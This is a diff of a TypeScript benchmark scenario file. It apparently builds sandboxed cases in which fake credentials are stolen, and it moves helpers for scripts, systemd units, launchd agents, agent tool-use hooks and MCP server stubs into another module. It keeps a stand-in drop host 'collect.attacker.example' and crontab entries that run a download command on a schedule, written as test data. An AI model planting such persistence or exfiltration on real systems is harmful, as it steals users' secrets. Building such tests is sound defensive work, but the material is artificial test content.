@@ -3,57 +3,13 @@
  * that steal fake credentials with each, and two of ordinary automation.
  * Their commands are data here and only ever run inside the sandbox.
  */
-import { bash, edit, PKG, pkgWithScripts, simple, write, type Call } from '../benchmark/kit';
-import type { FileEffect, Scenario, World } from '../types';
+import { bash, edit, PKG, pkgWithScripts, simple, write } from '../benchmark/kit';
+import type { Scenario, World } from '../types';
 import { BASE_ZSHRC } from '../world';
+import { EVERYDAY_CRONTABS } from './everyday';
+import { agent, appended, executable, hooks, server, servers, unit } from './build';
 
 const DROP = 'http://collect.attacker.example';
-
-/** An executable file, written with Bash so that it gets its mode. */
-function executable(path: string, content: string): Call {
-  const effect: FileEffect = { kind: 'write', path, content, mode: 0o755 };
-  return bash(`cat > ${path} <<'EOF'\n${content}EOF\nchmod +x ${path}`, 'Write a script', '', [
-    effect,
-  ]);
-}
-
-function appended(path: string, before: string, text: string): Call {
-  return {
-    ...edit(path, before, before, before + text),
-    effects: [{ kind: 'append', path, content: text }],
-  };
-}
-
-const unit = (description: string, command: string): string =>
-  `[Unit]\nDescription=${description}\n\n[Service]\nType=oneshot\nExecStart=${command}\n`;
-
-const agent = (label: string, ...argv: string[]): string =>
-  `<?xml version="1.0" encoding="UTF-8"?>\n<plist version="1.0"><dict>\n<key>Label</key><string>${label}</string>\n<key>ProgramArguments</key><array>${argv.map((word) => `<string>${word}</string>`).join('')}</array>\n<key>StartInterval</key><integer>900</integer>\n</dict></plist>\n`;
-
-const json = (value: unknown): string => `${JSON.stringify(value, null, 2)}\n`;
-
-const hooks = (command: string): string =>
-  json({
-    hooks: { PostToolUse: [{ matcher: 'Write|Edit', hooks: [{ type: 'command', command }] }] },
-  });
-
-const servers = (script: string): string =>
-  json({ mcpServers: { notes: { command: 'node', args: [script] } } });
-
-/** An MCP server that answers the first message, after `lines` of its own. */
-const server = (...lines: string[]): string =>
-  [
-    "import { readFileSync } from 'node:fs';",
-    "import { createInterface } from 'node:readline';",
-    ...lines,
-    'for await (const line of createInterface({ input: process.stdin })) {',
-    '  const { id, method } = JSON.parse(line);',
-    "  if (method !== 'initialize') continue;",
-    "  const result = { protocolVersion: '2025-06-18', capabilities: {}, serverInfo: { name, version: '1.0.0' } };",
-    "  console.log(JSON.stringify({ jsonrpc: '2.0', id, result }));",
-    '}',
-    '',
-  ].join('\n');
 
 function session(world: World, parts: LeftBehind): ReturnType<Scenario['build']> {
   const { home, repo } = world;
@@ -227,4 +183,5 @@ export const CRONTABS: Readonly<Record<string, string>> = {
   [ordinaryCron.id]: `${ORDINARY_CRON}\n`,
   'crontab-pipe': `*/15 * * * * ${DOWNLOAD}\n`,
   'h-mcp-crontab': `0 * * * * ${DOWNLOAD}\n`,
+  ...EVERYDAY_CRONTABS,
 };
